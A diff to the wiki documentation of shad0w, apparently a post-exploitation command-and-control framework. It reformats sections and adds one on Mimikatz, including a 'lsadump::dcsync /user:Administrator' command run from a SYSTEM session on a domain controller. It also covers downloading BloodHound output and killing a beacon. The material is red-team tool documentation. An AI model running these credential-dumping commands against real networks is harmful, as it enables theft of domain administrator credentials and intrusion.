@@ -38,6 +38,10 @@
 * [.NET Enumeration](https://github.com/bats3c/shad0w/wiki#net-enumeration)  
 * [GhostPack](https://github.com/bats3c/shad0w/wiki#ghostpack)  
 * [BloodHound](https://github.com/bats3c/shad0w/wiki#bloodhound)  
+* [Mimikatz](https://github.com/bats3c/shad0w/wiki#mimikatz)  
+* [Killing a Beacon](https://github.com/bats3c/shad0w/wiki#killing-a-beacon)
+
+[The Future](https://github.com/bats3c/shad0w/wiki#the-future)  
 ***
 
 # Introduction
@@ -467,19 +471,29 @@ Once sharphound has run, use `download` to download the output.
 shad0w(SYSTEM@DC01) ≫ download 20200920035847_BloodHound.zip
 ```
 
+[screenshot]
+
 ### Mimikatz
 
-This extends features even further allowing you to perform actions such as dcsync and pth much easier.
+This option extends features even further allowing you to perform actions such as dcsync and pth.
 
+```
 shad0w(SYSTEM@DC01) ≫ mimikatz -x "lsadump::dcsync /user:Administrator"
+```
 
-### Killing A Beacon
+[screenshot]
+
+### Killing a Beacon
 
 Use `die` to kill a beacon. You will receive a warning. When you provide the -y command the beacon will be killed.
 
+```
 shad0w(SYSTEM@DC01) ≫ die
 shad0w(SYSTEM@DC01) ≫ die -y
+```
+
+[screenshot]
 
 # The Future
 
-I am working on implementing a team server and GUI clients along with some cool new features. If you want to help with the development, feel free to make pull requests or DM me on twitter @_batsec_.
+I am working on implementing a team server and GUI clients along with some cool new features. If you want to help with the development, feel free to make pull requests or DM me on twitter @_batsec_ or on Discord at Porchetta Industries and the shad0w channel.
